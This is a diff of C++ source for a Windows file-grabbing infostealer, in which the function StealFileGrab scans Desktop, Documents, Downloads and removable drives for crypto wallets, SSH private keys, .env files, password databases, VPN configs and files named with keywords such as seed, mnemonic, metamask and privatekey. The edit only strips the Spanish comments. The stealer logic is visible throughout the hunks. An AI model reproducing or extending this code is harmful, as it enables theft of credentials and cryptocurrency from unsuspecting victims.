@@ -1,4 +1,4 @@
-#include "files.h"
+﻿#include "files.h"
 #include "../utils/str.h"
 #include <windows.h>
 #include <filesystem>
@@ -64,7 +64,7 @@ struct FCtx {
     std::set<std::string> seen;
 };
 
-// Extensiones que siempre se aceptan (independiente del nombre)
+
 static bool FAlwaysExt(const std::string& ext) {
     return ext == ".pem" || ext == ".ppk" || ext == ".ovpn" ||
            ext == ".kdbx" || ext == ".rdp" || ext == ".asc" ||
@@ -73,12 +73,12 @@ static bool FAlwaysExt(const std::string& ext) {
 }
 
 static bool FNameHit(const std::string& flower, const std::string& ext) {
-    // Nombres exactos de alto valor
+
     if (flower == "wallet.dat" || flower == "id_rsa" || flower == "id_dsa" ||
         flower == "id_ecdsa" || flower == "id_ed25519" || flower == ".env")
         return true;
     if (FAlwaysExt(ext)) return true;
-    // Keywords: solo si la extension es legible/pequena (evita .exe/.dll/.zip)
+
     static const char* kws[] = {"seed", "mnemonic", "metamask", "phantom",
         "backpack", "solflare", "ledger", "trezor", "exodus", "electrum",
         "backup", "password", "passwd", "passw", "secret", "privatekey",
@@ -131,7 +131,7 @@ static void FScanDir(FCtx& c, const std::string& dir, const std::string& zipPre,
         std::string fn;
         try { fn = p.filename().string(); } catch (...) { return true; }
         if (fn.empty() || fn[0] == '.') return true;
-        // Salta accesos directos y binarios obvios
+
         std::string ext;
         try { ext = FLower(p.extension().string()); } catch (...) { ext.clear(); }
         if (ext == ".exe" || ext == ".dll" || ext == ".msi" || ext == ".sys" ||
@@ -166,7 +166,7 @@ static void FScanDir(FCtx& c, const std::string& dir, const std::string& zipPre,
         int depth_guard = 0;
         for (; it != end; ++it) {
             if ((int)c.o->files.size() >= kMaxFiles || c.total >= kMaxTotal) break;
-            if (++depth_guard > 4000) break;  // tope de entradas recorridas
+            if (++depth_guard > 4000) break;
             std::error_code ec2;
             bool reg = false;
             try { reg = it->is_regular_file(ec2); } catch (...) { reg = false; }
@@ -202,7 +202,7 @@ FileGrabOut StealFileGrab() {
             FScanDir(c, home + "\\Documents", "Files/Documents", true);
             FScanDir(c, home + "\\Downloads", "Files/Downloads", true);
         }
-        // USB / removibles: raiz + 1 nivel (profundidad <= 2 ya limita)
+
         wchar_t drives[512];
         DWORD n = GetLogicalDriveStringsW(512, drives);
         if (n && n < 512) {
